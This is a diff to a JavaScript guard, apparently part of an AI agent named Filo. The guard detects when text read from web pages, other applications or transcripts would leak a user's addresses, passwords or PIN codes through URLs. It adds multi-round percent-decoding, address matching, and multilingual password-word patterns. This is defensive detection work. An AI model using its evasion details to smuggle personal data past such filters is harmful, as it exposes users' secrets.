@@ -64,14 +64,44 @@
   // forma alfanumerica minuscola, così "Mario_Rossi", "mario.rossi" e
   // "MarioRossi" collassano sulla stessa chiave e i separatori non aiutano a
   // evadere il match.
-  // Ogni sequenza «%xx» si decodifica per conto suo: un solo «%» spaiato non deve spegnere la
-  // decodifica dell'intero indirizzo (#810).
-  function decodificaPercento(s) {
-    return s.replace(/(?:%[0-9A-Fa-f]{2})+/g, (pezzo) => {
-      try { return decodeURIComponent(pezzo); } catch (_) {
-        return pezzo.replace(/%([0-9A-Fa-f]{2})/g, (m, h) => (parseInt(h, 16) < 128 ? String.fromCharCode(parseInt(h, 16)) : m));
+  // Ogni carattere «%xx» (o i due, tre, quattro di una lettera UTF-8) si decodifica per conto suo: un «%» spaiato o una
+  // sequenza rotta restano come sono e non spengono la decodifica del resto (#810). Un posto solo per qui e per il
+  // pavimento, che con `posti` sa dove sta nel testo codificato ogni carattere decodificato (`da`, `a` esclusa) e
+  // toglie dall'indirizzo il pezzo codificato di quello che legge decodificato (#1403.74). `piu`: il «+» è uno spazio.
+  const HEX2 = /^%[0-9A-Fa-f]{2}$/;
+  const SEQUENZA = /^(?:%[0-9A-Fa-f]{2})+$/;
+  function decodificaConPosti(s, { piu = false, posti = true } = {}) {
+    const t = String(s == null ? '' : s);
+    let testo = '';
+    const da = posti ? [] : null;
+    const a = posti ? [] : null;
+    const metti = (c, i, j) => {
+      if (posti) for (let k = 0; k < c.length; k++) { da.push(i); a.push(j); }
+      testo += c;
+    };
+    for (let i = 0; i < t.length;) {
+      if (t[i] === '%' && HEX2.test(t.substr(i, 3))) {
+        const b = parseInt(t.substr(i + 1, 2), 16);
+        const n = b < 0x80 ? 1 : b >= 0xC2 && b < 0xE0 ? 2 : b >= 0xE0 && b < 0xF0 ? 3 : b >= 0xF0 && b < 0xF5 ? 4 : 0;
+        const pezzo = n ? t.substr(i, 3 * n) : '';
+        let c = null;
+        if (n && pezzo.length === 3 * n && SEQUENZA.test(pezzo)) {
+          try { c = decodeURIComponent(pezzo); } catch (_) { c = null; }
+        }
+        if (c) { metti(c, i, i + 3 * n); i += 3 * n; continue; }
       }
-    });
+      metti(piu && t[i] === '+' ? ' ' : t[i], i, i + 1);
+      i++;
+    }
+    return { testo, da, a };
+  }
+  function decodificaPercento(s) {
+    return s.includes('%') ? decodificaConPosti(s, { posti: false }).testo : s;
+  }
+  // Come si legge un indirizzo, qui e nel pavimento: fino a tre giri, e a ogni giro ogni «+» è uno spazio (#1403.74).
+  const GIRI_DI_DECODIFICA = 3;
+  function giroDiDecodifica(s, { posti = true } = {}) {
+    return decodificaConPosti(s, { piu: true, posti });
   }
 
   // Cifre e lettere di altri alfabeti nella forma base: chi riceve le riporta all'ASCII, quindi una scrittura nuova non è
@@ -95,8 +125,8 @@
     const raw = String(url || '');
     const pieces = [raw];
     let cur = raw;
-    for (let i = 0; i < 3; i++) {
-      const dec = decodificaPercento(cur.replace(/\+/g, ' '));
+    for (let i = 0; i < GIRI_DI_DECODIFICA; i++) {
+      const dec = giroDiDecodifica(cur, { posti: false }).testo;
       if (dec === cur) break;
       pieces.push(dec);
       cur = dec;
@@ -282,13 +312,26 @@
   const PRIMA_DEL_CIVICO = /^(?:n|nr|no|num|civico|#)\.?$/;
   const soloAlnum = (s) => String(s || '').replace(/[^a-z0-9]+/g, '');
 
+  // Le parole del nome che in un indirizzo scritto altrove si omettono o cambiano: articoli, preposizioni, numeri romani.
+  const FUORI_DAL_NOME = /^(?:di|da|de|del|dei|degli|della|delle|dello|dal|la|le|lo|il|gli|of|the|[ivxlc]+)$/;
+  const MIN_NOME = 4;
   // «via Garibaldi 12» → «garibaldi12», «10 Downing Street» → «10downing»: la via accanto al civico, come esce in un URL.
-  function indirizziNelTesto(testo) {
+  // `nomi`: la parola più lunga del nome col civico, che un URL può portare in qualunque ordine e campo (#868.13).
+  function indirizziNelTesto(testo, nomi = null) {
     const out = new Set();
     const parole = testo.split(/\s+/).filter(Boolean);
     const civico = (w) => {
       const m = w.replace(/^(?:n|nr|no|num)\.?(?=\d)/, '').match(CIVICO);
       return m ? m[1] + (m[2] || '') : '';
+    };
+    const nome = (da, a, n) => {
+      if (!nomi) return;
+      let lunga = '';
+      for (let x = da; x < a; x++) {
+        const w = soloAlnum(parole[x]);
+        if (w.length > lunga.length && !FUORI_DAL_NOME.test(w) && !PRIMA_DEL_CIVICO.test(parole[x])) lunga = w;
+      }
+      if (lunga.length >= MIN_NOME) nomi.push({ nome: lunga, civico: n.replace(/\D+/g, '') });
     };
     for (let i = 0; i < parole.length; i++) {
       if (!TIPI_VIA.has(parole[i].replace(/[.,;:]+$/, '').replace(/\./g, ''))) continue;
@@ -299,6 +342,7 @@
         while (k > i && PRIMA_DEL_CIVICO.test(parole[k])) k--;
         const t = k > i ? soloAlnum(parole[k]) + n : '';
         if (t.length >= MIN_TOKEN) out.add(t);
+        nome(i + 1, k + 1, n);
         break;
       }
       for (let j = i - 1; j >= Math.max(0, i - 4); j--) {
@@ -306,16 +350,23 @@
         if (!n) continue;
         const t = n + soloAlnum(parole[j + 1]);
         if (t.length >= MIN_TOKEN) out.add(t);
+        nome(j + 1, i, n);
         break;
       }
     }
     return out;
   }
 
+  // Nome e civico tutti e due in ciò che esce, separati da qualunque cosa: un «12» o un «garibaldi» da soli no.
+  function indirizzoFuori({ nome, civico }, esposto, testoFuori) {
+    if (!civico || !esposto.includes(nome)) return false;
+    return new RegExp(`(?<![0-9])${civico}(?![0-9])`).test(testoFuori);
+  }
+
   // I dati che si riconoscono da soli: email, parole con una cifra (codici, CAP, targhe), indirizzi di casa. Le email
   // si cercano parola per parola: su un testo incollato lunghissimo la regex sull'intero sarebbe quadratica.
   const EMAIL = /^[^a-z0-9]*([a-z0-9._%+-]+)@[a-z0-9.-]+\.[a-z]{2,}/;
-  function datiScritti(testo) {
+  function datiScritti(testo, nomi = null) {
     const out = new Set();
     for (const w of testo.split(/\s+/)) {
       const m = w.length <= 320 && w.includes('@') ? w.match(EMAIL) : null;
@@ -325,40 +376,49 @@
       if (local.length >= MIN_TOKEN) out.add(local);
     }
     for (const w of testo.split(/[^a-z0-9]+/)) if (w.length >= MIN_TOKEN && /\d/.test(w)) out.add(w);
-    for (const t of indirizziNelTesto(testo)) out.add(t);
+    for (const t of indirizziNelTesto(testo, nomi)) out.add(t);
     return out;
   }
 
   // I nomi della password nelle altre lingue, con le loro desinenze: un posto solo per la chat (qui e
   // riservatiNelTesto.js) e per le etichette del pavimento (pavimento.js). Il confine lo porta la lista, perché \b non
-  // vede le lettere fuori dall'ASCII («şifre», «пароль»); le scritture senza spazi non ne hanno. Le desinenze sono
-  // scritte, non una coda di lettere: «Lösenordshanterare» è il gestore, non l'etichetta. Prove:
-  // tests/unit/passwordAltreLingue.test.mjs.
-  // Il punto di domanda greco (U+037E) e la ano teleia (U+0387) stanno fra le lettere greche ma chiudono la parola.
-  const LETTERA = '[A-Za-z0-9\\u00C0-\\u024F\\u0370-\\u037D\\u037F-\\u0386\\u0388-\\u03FF\\u0400-\\u052F\\u1E00-\\u1EFF]';
+  // vede le lettere fuori dall'ASCII («şifre»); le scritture senza spazi non ne hanno. Le desinenze sono
+  // scritte, non una coda di lettere: «Lösenordshanterare» è il gestore, non l'etichetta. Quelle fuori dall'alfabeto
+  // latino le tiene campiSegreti.js (ETICHETTE_NON_LATINE). Prove: tests/unit/passwordAltreLingue.test.mjs.
+  if (!global.SN_CAMPI_SEGRETI && typeof require === 'function') require('./campiSegreti.js');
+  const NON_LATINI = global.SN_CAMPI_SEGRETI.crea({}, () => false);
+  const LETTERA = NON_LATINI.LETTERA;
   // «parola» è anche l'italiano: il rumeno conta con chi la possiede, col wifi o dopo chi la chiede («care e parola»).
-  // «palabra clave» è la parola chiave; «κωδικός» è ogni codice: il postale e quelli di prodotto o d'ordine restano.
+  // «palabra clave» è la parola chiave. I controlli all'indietro dopo la parola: messi prima, a ogni posto di una fila
+  // di spazi rileggerebbero tutta la fila, e una pagina con migliaia di spazi fermava Filo per secondi (#2673.10).
   const PAROLE_PASSWORD = [
-    'mot\\s+de\\s+passe', 'passwort', 'kennwort', 'contrase[ñn]as?', 'contrasenyes', 'contrasenya', '(?<!palabras?\\s+)claves?',
+    'mot\\s+de\\s+passe', 'passwort', 'kennwort', 'contrase[ñn]as?', 'contrasenyes', 'contrasenya', 'clave(?<!palabras?\\s+clave)s?',
     'senhas?', 'palavras?-passe', 'wachtwoord(?:en)?', 'has[łl](?:o|a|em|u)', 'parol(?:ă|a\\s+de|ei)',
     'parola\\s+(?:mea|ta|noastr[ăa]|voastr[ăa]|wi-?fi|wlan|router|re[țţt]elei|contului)',
-    '(?<=(?<![A-Za-z\\u00C0-\\u024F])(?:care\\s+(?:e|este|era)|d[ăa]-mi|trimite-mi|spune-mi|zi-mi|[șşs]tii|ai)\\s+)parola',
+    'parola(?<=(?<![A-Za-z\\u00C0-\\u024F])(?:care\\s+(?:e|este|era)|d[ăa]-mi|trimite-mi|spune-mi|zi-mi|[șşs]tii|ai)\\s+parola)',
     'parool(?:i|e)?', 'l[öo]senord(?:et|en)?', 'passord(?:et|ene)?', 'adgangskode(?:n|r|rne)?', 'kodeord(?:et)?',
     'salasan(?:a|an|aa|asi|ani)', 'jelsz(?:[óo]t?|av(?:a|ad|am|ak|at)?)', 'hesl(?:o|a|em|u|e)', 'gesl(?:o|a|om|u)',
     '[şs][iİı]\\u0307?fre(?:si|yi|n|niz|nizi|ler|m|mi|min|miz|ni|nin)?', 'lozink(?:a|e|u|om|i)', 'slapta[žz]od(?:is|į|žio|i)',
     'm[ậa]t\\s+kh[ẩa]u', 'kata\\s+(?:sandi|laluan)',
-    '(?<!ταχυδρομικ\\S{0,3}\\s+)κωδικ(?:[ωώ]ν|[οό][υύιί]?[ςσ]?)(?!\\s+(?:προ[ϊι][οό]ντ|πελ[αά]τ|παραγγελ|κρ[αά]τησ|αποστολ|παρακολο[υύ]θ|εκπτ|[εέ]κπτ|κουπον|προσφορ|ταχυδρομ|αφμ|ειδ))',
-    'συνθηματικ[οόάαύυ]{1,2}',
   ];
-  // Il russo, l'ucraino, il bulgaro e il serbo declinano troppo per scriverle tutte: lì vale la radice.
-  const RADICI_PASSWORD = ['парол', 'лозинк'];
-  const NOMI_PASSWORD = `(?:(?<!${LETTERA})(?:(?:${PAROLE_PASSWORD.join('|')})(?!${LETTERA})|(?:${RADICI_PASSWORD.join('|')})${LETTERA}*)`
-    + '|密码|密碼|口令|パスワード|暗証番号|비밀번호|패스워드|암호|كلمة\\s+(?:المرور|السر)|סיסמ[הא]|पासवर्ड|รหัสผ่าน|رمز\\s+عبور)';
+  const NOMI_PASSWORD = `(?:(?<!${LETTERA})(?:${PAROLE_PASSWORD.join('|')})(?!${LETTERA})|${NON_LATINI.ETICHETTE_NON_LATINE})`;
   // Una password di sole lettere o un PIN di quattro cifre sono parole qualunque: li riconosce la parola che li
   // presenta. Conta ogni parola della frase che la segue, in qualunque giro di frase («password wifi gattonero», «il pin
   // del bancomat è 4821»); un codice solo se ha cifre, così «il codice in javascript» non fa di javascript un segreto.
   const PRESENTA_PASSWORD = new RegExp(`(?:\\b(?:password|passwd|pwd|psw|passphrase|passcode|parola d'ordine|parola chiave)\\b|${NOMI_PASSWORD})`, 'g');
-  const PRESENTA_CODICE = /(?<![\p{L}\p{N}_])(?:pin|codice|code|c[oó]digo|combinazione|otp)(?![\p{L}\p{N}_])/gu;
+  // Senza spazi fra le parole (cinese, giapponese, thai) il valore finisce dove ricomincia la frase.
+  const FRA_PAROLE = new RegExp(`[\\s${NON_LATINI.FINE_VALORE}]+`);
+  // I nomi del PIN senza «codice» («numero segreto», «Geheimzahl») li tiene il pavimento, che urlExfil precede nel loader.
+  // Il PUK sblocca la SIM come il PIN: chi lo chiede in chat chiede un codice (#2692.5).
+  let presentaCodice = null;
+  const PRESENTA_CODICE = () => {
+    if (presentaCodice) return presentaCodice;
+    if (!global.SN_PAVIMENTO && typeof require === 'function') require('./pavimento.js');
+    const pin = global.SN_PAVIMENTO ? `${global.SN_PAVIMENTO.NOMI_DEL_PIN}|` : '';
+    const re = new RegExp(`(?<![\\p{L}\\p{N}_])(?:${pin}pin|puk|codice|code|c[oó]digo|combinazione|otp)(?![\\p{L}\\p{N}_])`, 'giu');
+    if (pin) presentaCodice = re;
+    return re;
+  };
   const PAROLE_DOPO = 8;
   const RIEMPITIVI = new Set([
     'della', 'delle', 'dello', 'degli', 'nella', 'sulla', 'sempre', 'ancora', 'adesso', 'stessa', 'stesso', 'nuova',
@@ -366,21 +426,123 @@
     'scritto', 'cambiata', 'cambiato', 'router', 'account', 'email', 'casella', 'banca', 'bancomat', 'carta', 'portone',
     'cancello', 'allarme', 'telefono', 'cellulare', 'computer', 'invece', 'perché', 'perche', 'quindi', 'anche', 'about',
   ]);
-  function segretiDetti(testo) {
+  // Le virgolette, un posto solo per qui e per pavimento.js. Con lo spazio dentro («la password è « Mela!Verde77 »», la
+  // grafia francese) il valore è quello senza spazi (#1403.11). L'apostrofo attaccato a una parola («dell'altra») non
+  // apre né chiude; le altre virgolette sì, anche dopo «は». Dentro il valore un apostrofo fra due lettere o cifre
+  // («« l'Albero77 »») è della password, non la chiude. Gruppi: apertura, spazi, valore, spazi, chiusura.
+  const VIRGOLETTE = '«»“”„‚‘’‹›"\'「」『』';
+  const FRA_VIRGOLETTE = new RegExp(`((?<![\\p{L}\\p{N}])['‘‚]|[«»“„‹›"「『])([^\\S\\n]*)([^\\s${VIRGOLETTE}](?:(?:[^\\n${VIRGOLETTE}]|(?<=[\\p{L}\\p{N}])['’‘](?=[\\p{L}\\p{N}])){0,254}[^\\s${VIRGOLETTE}])?)([^\\S\\n]*)([»«”“›‹"」』]|['’‘](?![\\p{L}\\p{N}]))`, 'gu');
+  // Fra virgolette la punteggiatura è della password («la password è «Mela! Verde77»»): la frase finisce fuori (#1403.27).
+  const fineFrase = (coda) => {
+    const fuori = coda.replace(FRA_VIRGOLETTE, (q) => q.replace(/[.,;!?]/g, '_'));
+    const k = fuori.search(/\n|[.,;!?](?=\s|$)/);
+    return k < 0 ? coda : coda.slice(0, k);
+  };
+  // La frase dopo, che rimanda alla password senza nominarla: «la password scade, la nuova è …», «è sbagliata, prova …»,
+  // «expired, new one …», «cambiata ieri, adesso …» (#2695.4). Prove: tests/unit/passwordNellaFraseDopo.test.mjs.
+  // Davanti al rimando possono stare una congiunzione o un avverbio di raccordo: «, e la nuova è …», «, ma ora …»,
+  // «, comunque è …», «, quindi adesso è …». L'annuncio da solo rimanda solo dopo la virgola e con un raccordo o un verbo
+  // di cambio prima: «è cambiata, è …» sì, «la pass giornaliera, è carissima» no.
+  const RACCORDO = "(?<raccordo>(?:(?:e|ed|ma|però|pero|comunque|quindi|allora|poi|inoltre|cmq|and|but|so|anyway|however|et|mais|donc|y|und|aber|also)\\s+){0,2})";
+  let cambioDavanti = null;
+  const RINVIO = new RegExp('^(?:[.,;!?]+|\\n)[^\\S\\n]*' + RACCORDO + '(?:'
+    + "(?:(?:la|il|quella|quello|una|un)\\s+)?(?:nuov[ao]|giust[ao]|corrett[ao]|ver[ao]|vecchi[ao]|attuale|prossim[ao]|definitiv[ao])"
+    + '|(?:ri)?prova(?:\\s+con)?|usa|metti|inserisci|scrivi|digita|adesso|ora|invece|da\\s+(?:oggi|adesso|ora)'
+    + '|(?:ri)?(?:mett|impost|cambi)(?:ila|ilo|ala|alo)(?:\\s+(?:a|in|con|su))?|(?:te|ve|ti|vi|me|ce)\\s+la|eccola'
+    + "|(?:the\\s+)?(?:new|right|correct|real|old|current|next)(?:\\s+one)?|try(?:\\s+with)?|use|enter|type|now|instead"
+    + "|it['’]?s\\s+now|it\\s+is\\s+now|from\\s+now\\s+on|(?:set|change)\\s+it\\s+to|here\\s+it\\s+is|here['’]?s"
+    + "|(?:la\\s+|le\\s+)?nouve(?:lle|au)|essaie|essayez|maintenant|(?:la\\s+|el\\s+)?nuev[ao]"
+    + "|prueba|ahora|(?:das\\s+|die\\s+|der\\s+)?neue[sr]?|versuch(?:e|s)?|jetzt"
+    + "|(?<annuncio>è|e['’]|é|sarà|is|est|es|ist)"
+    + ')(?![\\p{L}\\p{N}])', 'u');
+  // Dopo il rimando annuncio, due punti, avverbi e modali si saltano, e il valore è la parola dopo. Di sole lettere senza
+  // annuncio solo se chiude la frase: «prova gattonero» sì, «adesso vado a cambiarla» no.
+  const CONGIUNZIONE = /^(?:e|ed|ma|o|oppure|altrimenti|poi|and|but|or|otherwise|then|ou|oder)$/u;
+  const ALTERNATIVA = /^(?:o|oppure|altrimenti|or|otherwise|ou|oder)$/u;
+  // Le parole che possono chiudere la frase dopo il valore senza essere il discorso che continua: «use … instead».
+  const IN_CODA = /^(?:invece|instead|please|grazie|thanks|pure|allora|adesso|ora|now|per|favore|plz|ok)$/u;
+  // Gli annunci che il guardiano non conta perché da soli presentano altro: «now it's …», «le nouveau est …».
+  const ANNUNCI_QUI = /^(?:it['’]?s|its|c['’]est|est|es|ist)$/u;
+  // Quello che dopo «prova», «adesso», «the new one is» è il resto del discorso: «prova con calma», «adesso entro»,
+  // «ora rinnovala», «try again», «is ready», «prova domani», «usa numeri», «now working», «adesso dimmi».
+  const SEGUITO_DEL_DISCORSO = /^(?:meglio|peggio|calma|basta|dopo|subito|pure|così|cosi|tardi|presto|pront[ao]|fatt[ao]|entr[aoi]|entrate|esc[oie]|arriv[aoi]|torn[aoi]|funzion[aoi]|aspetta|attendi|riavvia|grazie|later|soon|ready|done|works?|fine|thanks|please|domani|dopodomani|stasera|stanotte|stamattina|oggi|tomorrow|tonight|today|again|harder|better|numeri|simboli|lettere|caratteri|maiuscol[ae]|minuscol[ae]|numbers|symbols|letters|characters|strano|assurdo|normale|(?:di|da|fa|sta|va)mmi|\p{L}{3,}[aei](?:mi|ci)|\p{L}{3,}ing|\p{L}{3,}[aei]rl[aoie]|(?:rinnov|cambi|scriv|mett|prov|us|inserisc|ripet|digit|controll|salv|cancell)[aie](?:l[aoie]|mel[ao]|tel[ao]))$/u;
+  let avverbio = null;
+  const VIRGOLETTE_QUI = new RegExp(FRA_VIRGOLETTE.source, 'uy');
+  // Un elenco: anche l'alternativa dopo il valore («prova gattonero oppure micio77») è un valore.
+  function dopoIlRinvio(resto, { soloCifre, spiega, prima }) {
+    const r = RINVIO.exec(resto);
+    if (!r) return [];
+    const G = global.SN_GUARDIANO_STATICO;
+    if (!cambioDavanti && G) cambioDavanti = new RegExp(`(?<!\\p{L})(?:${G.CAMBI}|${G.PARTICIPI}|${G.PASSATI})(?!\\p{L})`, 'iu');
+    if (r.groups.annuncio && !(/^[,;]/.test(r[0]) && (r.groups.raccordo || (cambioDavanti && cambioDavanti.test(prima))))) return [];
+    if (!avverbio && G) avverbio = new RegExp(`^(?:${G.AVVERBIO}|${G.AVVERBI}|${G.MODALI})$`, 'u');
+    const seguito = fineFrase(resto.slice(r[0].length).replace(/^\s+/, ''));
+    const parole = seguito.split(FRA_PAROLE).filter(Boolean).slice(0, PAROLE_DOPO);
+    const pulita = (w) => w.replace(/^[^\p{L}\p{N}]+|[^\p{L}\p{N}]+$/gu, '');
+    // I due punti poco più avanti presentano il valore anche dopo un giro di parole: «la nuova te la scrivo qui: …».
+    // Non dopo un annuncio, e non se prima ci sono cifre: «la nuova è Gatto!Nero77: ricordatela» presenta già il valore.
+    let duePunti = parole.slice(0, 6).findIndex((w) => /:$/.test(w) && !/:\/\//.test(w));
+    // E solo se le parole prima la riprendono («te la …», «la nuova …», «it»): «è semplice: chiama» parla d'altro.
+    const davanti = parole.slice(0, duePunti + 1);
+    const ripresa = /(?:\bla|nuov[ao]|prossim[ao]|new(?:\s+one)?|next(?:\s+one)?|nouve(?:lle|au)|nuev[ao]|neue[sr]?)\s*$/iu.test(r[0])
+      || davanti.some((w) => /^(?:la|lo|l['’]\p{L}*|it|te|ve|me)$/iu.test(pulita(w)));
+    if (duePunti > -1 && (!ripresa || davanti.some((w) => /\d/.test(w) || (G && G.ANNUNCI.includes(pulita(w))) || ANNUNCI_QUI.test(pulita(w))))) duePunti = -1;
+    let annunciato = false;
+    let da = 0;
+    const out = [];
+    for (let k = 0; k < parole.length; k++) {
+      const w = parole[k];
+      da = seguito.indexOf(w, da);
+      const t = pulita(w);
+      if (/^[:=]+$/.test(w) || (G && G.ANNUNCI.includes(t)) || ANNUNCI_QUI.test(t)) { annunciato = true; continue; }
+      if (k <= duePunti) { annunciato = k === duePunti; continue; }
+      if (avverbio && avverbio.test(t)) continue;
+      // Fra virgolette il valore è tutto quello che chiudono, anche con gli spazi: «prova «Mela! Verde77»».
+      VIRGOLETTE_QUI.lastIndex = da;
+      const fra = VIRGOLETTE_QUI.exec(seguito);
+      if (fra) return fra[3].length >= 4 && (!soloCifre || /^\d+$/.test(fra[3])) ? [...out, { valore: fra[3], regola: 'password', rinvio: true }] : out;
+      const cifre = /\d/.test(t);
+      let preso = null;
+      // Un codice solo se è un numero: «il codice sconto è scaduto, prova BENVENUTO10» resta.
+      if (cifre) {
+        if (soloAlnum(t).length >= 4 && (!soloCifre || /^\d+$/.test(t))) preso = { valore: t, regola: 'codice', rinvio: true };
+      } else {
+        // Dopo un punto comincia un altro discorso: lì la parola qualunque vuole l'annuncio («La nuova è …»).
+        const resto = parole.slice(k + 1).map(pulita);
+        const chiude = /^[,;]/.test(r[0]) && (!resto.length || CONGIUNZIONE.test(resto[0]) || resto.every((x) => IN_CODA.test(x)));
+        if (!(soloCifre || t.length < MIN_TOKEN || RIEMPITIVI.has(t) || SEGUITO_DEL_DISCORSO.test(t) || (spiega && spiega(parole, k))
+          || !(annunciato || chiude))) preso = { valore: t, regola: 'password', rinvio: true };
+      }
+      if (!preso) return out;
+      out.push(preso);
+      if (!ALTERNATIVA.test(pulita(parole[k + 1] || ''))) return out;
+      k++;
+    }
+    return out;
+  }
+  // `spiega(parole, k)`: la parola k della frase spiega la password («va cambiata ogni 90 giorni») e, di sole lettere, non
+  // è il valore. Chi toglie il testo (correttoreRiservati.js) la passa; chi lo confronta con un URL no.
+  function segretiDetti(testo, { spiega = null } = {}) {
     const out = [];
     const prendi = (re, soloCifre) => {
       for (const m of testo.matchAll(re)) {
-        const coda = testo.slice(m.index + m[0].length, m.index + m[0].length + 200).split(/\n|[.,;!?](?=\s|$)/)[0];
-        for (const w of coda.split(/\s+/).filter(Boolean).slice(0, PAROLE_DOPO)) {
+        const da = m.index + m[0].length;
+        const coda = fineFrase(testo.slice(da, da + 200));
+        const parole = coda.split(FRA_PAROLE).filter(Boolean).slice(0, PAROLE_DOPO);
+        for (const [k, w] of parole.entries()) {
           const t = w.replace(/^[^\p{L}\p{N}]+|[^\p{L}\p{N}]+$/gu, '');
           const cifre = /\d/.test(t);
-          if (cifre ? soloAlnum(t).length < 4 : (soloCifre || t.length < MIN_TOKEN || RIEMPITIVI.has(t))) continue;
+          const spiegata = !cifre && !!spiega && !!spiega(parole, k);
+          if (cifre ? soloAlnum(t).length < 4 : (soloCifre || spiegata || t.length < MIN_TOKEN || RIEMPITIVI.has(t))) continue;
           out.push({ valore: t, regola: cifre ? 'codice' : 'password' });
+        }
+        if (coda.length < 200) {
+          out.push(...dopoIlRinvio(testo.slice(da + coda.length, da + coda.length + 200), { soloCifre, spiega, prima: testo.slice(Math.max(0, m.index - 60), da + coda.length) }));
         }
       }
     };
     prendi(PRESENTA_PASSWORD, false);
-    prendi(PRESENTA_CODICE, true);
+    prendi(PRESENTA_CODICE(), true);
     return out;
   }
 
@@ -419,7 +581,19 @@
     // Al contrario esce uguale: chi riceve lo rigira.
     const rovescia = (s) => [...s].reverse().join('');
     const esposti = [esposto, rovescia(esposto)];
-    for (const t of datiScritti(testo)) if (esposti.some((e) => e.includes(t)) && !suo(t)) return { reason };
+    const nomi = [];
+    for (const t of datiScritti(testo, nomi)) if (esposti.some((e) => e.includes(t)) && !suo(t)) return { reason };
+    if (nomi.length) {
+      const testoFuori = fuori.forme.join(' ').toLowerCase();
+      const dettoAdesso = (x) => indirizzoFuori(x, dAlnum, d);
+      const visti = new Set();
+      for (const x of nomi) {
+        const k = `${x.nome} ${x.civico}`;
+        if (visti.has(k)) continue;
+        visti.add(k);
+        if (indirizzoFuori(x, esposto, testoFuori) && !dettoAdesso(x)) return { reason };
+      }
+    }
     const detti = segretiDetti(testo);
     if (detti.length) {
       const nellaDomanda = d.trim() ? formeDi(d) : null;
@@ -522,6 +696,12 @@
           .map(testo).filter((t) => t.trim()).join('\n');
         const t = [testo(out.testo), titoli].filter((x) => x.trim()).join('\n');
         if (t.trim()) { nonFidato = true; pezzi.push(t); daFuori(t, 'da una finestra guardata sullo schermo'); }
+      } else if (type === 'USA_COMPUTER') {
+        // #781 — i controlli e i titoli di un'altra applicazione l'hanno scritti altri: come l'uscita di un comando.
+        const titoli = [out.finestra, ...(Array.isArray(out.elenco) ? out.elenco.map((v) => v && `${testo(v.applicazione)} ${testo(v.titolo)}`) : [])]
+          .map(testo).filter((t) => t.trim()).join('\n');
+        const t = [testo(out.albero), titoli].filter((x) => x.trim()).join('\n');
+        if (t.trim()) { nonFidato = true; pezzi.push(t); daFuori(t, "da una finestra di un'altra applicazione"); }
       } else if (type === 'LEGGI_DOCUMENTO') {
         if (testo(out.text)) { nonFidato = true; pezzi.push(out.text); daFuori(out.text, 'da un documento'); }
       } else if (type === 'CERCA_DOCUMENTI') {
@@ -552,12 +732,23 @@
         conversazioni.push(t);
         pezzi.push(t);
         if (t.trim() && (out.esterno || Number(out.classeLetta) > 1)) { nonFidato = true; daFuori(t, 'dal filo riletto'); }
+      } else if (type === 'LEGGI_ESITO') {
+        // Un'altra pagina di un esito: di fuori quando lo era l'esito intero (la sua fonte, tenuta con le pagine).
+        const t = testo(out.testo);
+        pezzi.push(t);
+        if (t.trim() && out.fonte) { nonFidato = true; daFuori(t, "dal seguito di un esito lungo"); }
       } else if (type === 'LEGGI_PAGINA') {
         // Una pagina letta è testo di sconosciuti (#553): i suoi codici non escono, e il suo indirizzo il modello l'ha visto.
         if (!out.ok) continue;
         nonFidato = true;
         if (out.url) linkNoti.add(chiaveLink(out.url));
         daFuori(`${testo(out.titolo)}\n${testo(out.testo)}`, fonteDallaPagina(out.url ? hostDi(out.url) : '', FONTI_DI_PAGINA.letta));
+      } else if (type === 'TRASCRIVI_MEDIA') {
+        // Il parlato di un audio del web è testo di sconosciuti come una pagina letta (#519).
+        if (!out.trascrizione) continue;
+        nonFidato = true;
+        if (out.trascritto) linkNoti.add(chiaveLink(out.trascritto));
+        daFuori(testo(out.trascrizione), fonteDallaPagina(out.trascritto ? hostDi(out.trascritto) : '', FONTI_DI_PAGINA.letta));
       } else if (type === 'SCHEDE_CHIUSE' || type === 'RIAPRI_SCHEDA') {
         // #884 — titoli e riassunti delle schede chiuse li hanno scritti i siti (o un modello leggendoli): testo di fuori.
         const schede = type === 'RIAPRI_SCHEDA' ? (out.titolo || out.riassunto ? [out] : [])
@@ -566,17 +757,18 @@
         for (const p of schede) if (p.url) linkNoti.add(chiaveLink(p.url));
         const t = schede.map((p) => `${testo(p.titolo)}\n${testo(p.riassunto)}`).join('\n');
         if (t.trim()) { pezzi.push(t); daFuori(t, 'dalle schede chiuse'); }
-      } else if (type === 'CERCA_SALVATE' || type === 'APRI_SALVATA') {
+      } else if (type === 'CERCA_SALVATE' || type === 'APRI_SALVATA' || type === 'TOGLI_SALVATA') {
         // #845 — cosa ha salvato l'utente, con titoli scritti dai siti. Una pagina si riapre tale e quale, come i link di
         // una ricerca; i suoi pezzi dentro un altro indirizzo chiedono l'OK (`salvate`, in assess). Gli indirizzi non
         // vanno fra i testi di fuori: un codice nel loro indirizzo fermerebbe la pagina stessa, anche dalla lista.
         const pagine = type === 'APRI_SALVATA'
           ? (out.aperta ? [{ title: out.titolo, url: out.url }] : [])
-          : (Array.isArray(out.pagine) ? out.pagine : []).filter(Boolean);
+          : type === 'TOGLI_SALVATA' ? (out.url ? [{ title: out.titolo, url: out.url }] : [])
+            : (Array.isArray(out.pagine) ? out.pagine : []).filter(Boolean);
         if (pagine.length) nonFidato = true;
         for (const p of pagine) if (p.url) linkNoti.add(chiaveLink(p.url));
-        for (const p of pagine) salvate.push(`${testo(p.title)}\n${testo(p.url)}\n${testo(p.categoria)}`);
-        daFuori(pagine.map((p) => `${testo(p.title)}\n${testo(p.categoria)}`).join('\n'), 'dalle pagine salvate per dopo');
+        for (const p of pagine) salvate.push(`${testo(p.title)}\n${testo(p.url)}`);
+        daFuori(pagine.map((p) => testo(p.title)).join('\n'), 'dalle pagine salvate per dopo');
       } else if (type === 'CERCA_WEB') {
         const results = Array.isArray(out.results) ? out.results : [];
         if (results.length) nonFidato = true;
@@ -654,14 +846,24 @@
   const USCITE = Object.freeze({
     NAVIGA: "non ho aperto l'indirizzo",
     LEGGI_PAGINA: 'non ho letto la pagina',
+    TRASCRIVI_MEDIA: 'non ho trascritto l\'audio',
+    RITAGLIA_VIDEO: 'non ho scaricato il video',
     CERCA_WEB: 'non ho fatto la ricerca',
     IMMAGINI_WEB: 'non ho cercato le immagini',
     ESEGUI_COMANDO: 'non ho eseguito il comando',
     INVIA_FEEDBACK: 'non ho inviato il feedback',
     APRI_FILE: 'non ho preparato il collegamento',
     APRI_SALVATA: 'non ho aperto la pagina salvata',
+    // Un link scritto in chat e salvato per dopo fa chiedere la sua icona al sito (#845.1): esce come un NAVIGA.
+    SALVA_PER_DOPO: 'non ho salvato il link',
     CERCA_DOCUMENTI: 'non ho cercato fra i documenti',
+    // #810.13 — un documento su un altro computer: il suo nome lo legge quel computer, prima ancora del testo.
+    LEGGI_DOCUMENTO: 'non ho letto il documento',
